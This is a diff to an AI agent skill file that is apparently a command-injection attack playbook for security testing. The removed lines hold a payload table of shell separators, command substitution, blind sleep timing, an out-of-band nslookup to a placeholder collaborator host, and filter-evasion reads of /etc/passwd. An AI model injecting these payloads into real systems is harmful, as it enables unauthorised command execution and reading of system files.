@@ -1,35 +1,6 @@
 ---
+description: Use when hunting command injection — user input reaching shell commands, blind CMDi via OOB, argument injection, OS command chaining, or converter/import pipeline abuse.
 name: cmdi-command-injection
-description: >-
-  Command injection playbook. Use when user input may reach shell commands, process execution, converters, import pipelines, or blind out-of-band command sinks.
----
-
-# SKILL: OS Command Injection — Expert Attack Playbook
-
-> **AI LOAD INSTRUCTION**: Expert command injection techniques. Covers all shell metacharacters, blind injection, time-based detection, OOB exfiltration, polyglot payloads, and real-world code patterns. Base models miss subtle injection through unexpected input vectors.
-
-## 0. RELATED ROUTING
-
-Before going deep, you can first load:
-
-- [upload insecure files](../upload-insecure-files/SKILL.md) when the shell sink is part of a broader upload, import, or conversion workflow
-
-### First-pass payload families
-
-| Context | Start With | Backup |
-|---|---|---|
-| generic shell separator | `;id` | `&&id` |
-| quoted argument | `";id;"` | `';id;'` |
-| blind timing | `;sleep 5` | `& timeout /T 5 /NOBREAK` |
-| command substitution | `$(id)` | `` `id` `` |
-| out-of-band DNS | `;nslookup token.collab` | Windows `nslookup` variant |
-
-```text
-cat$IFS/etc/passwd
-{cat,/etc/passwd}
-%0aid
-```
-
 ---
 
 ## 1. SHELL METACHARACTERS (INJECTION OPERATORS)
